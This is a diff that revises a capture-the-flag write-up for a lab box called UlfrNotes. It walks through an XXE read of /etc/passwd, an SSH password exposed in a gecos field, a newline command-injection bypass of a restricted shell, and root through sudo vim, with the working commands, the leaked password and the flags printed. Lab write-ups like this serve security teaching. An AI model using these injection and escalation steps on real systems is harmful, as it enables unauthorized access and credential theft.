@@ -1,6 +1,6 @@
 ## The box
 
-UlfrNotes is an Express app with an XML note import. The chain is an XXE read of /etc/passwd, a gecos field that leaks the SSH password, a restricted shell with a newline filter bypass, and a sudo vim rule with an exact argv match.
+UlfrNotes is an Express app with an XML note import. The chain is an XXE read of /etc/passwd, a gecos field that leaks the SSH password, a restricted shell with a newline filter bypass, and a sudo vim rule with an exact argv match. Both flags.
 
 ## XXE in the notes import
 
@@ -12,17 +12,19 @@ $ curl -s -X POST http://target:PORT/notes -b cookie.txt \
 ... TL:x:1000:1000:n3sTc0n83k)m,...
 ```
 
-The user TL has the SSH password sitting in the gecos field.
+The user TL has the SSH password sitting in the gecos field. The entrypoint script at / reveals the flag contract: FLAG_USER lands at /home/TL/flag.txt and FLAG_ROOT at /root/flag.txt, both 400.
 
 ## The restricted shell
 
-SSH drops into /usr/local/bin/tlsh, a small bash script rather than a binary. It whitelists ls, pwd, id and cat, rejects a set of shell metacharacters with grep, then runs the line through bash -c. The filter misses newlines, and the whitelist only checks the first word:
+SSH drops into /usr/local/bin/tlsh, a 1.1KB bash script rather than a binary. It whitelists ls, pwd, id and cat, rejects a set of shell metacharacters with grep, then runs the line through bash -c. The filter misses newlines, and the whitelist only checks the first word:
 
 ```bash
 $ ssh host $'id\ncat flag.txt'
 uid=1000(tl)
 nestcon{ns3m_user_ecf923a72ac0}
 ```
+
+The newline injection works because grep scans the raw line and \n is not in the rejected character class, while the whitelist check only inspects the first word of each line.
 
 ## Root, sudo vim
 
@@ -38,4 +40,4 @@ $ sudo cat /root/flag.txt
 nestcon{ns3m_root_8284e9e3dc8e}
 ```
 
-Details that matter: vim marks the file readonly so the write needs the bang, and a crashed session leaves a .swp file that only triggers the recovery warning.
+Details that matter: vim marks the file readonly so the write needs the bang, a crashed session leaves a .swp file that only triggers the recovery warning, and the keystrokes need 0.5 to 1 second delays through the pty.
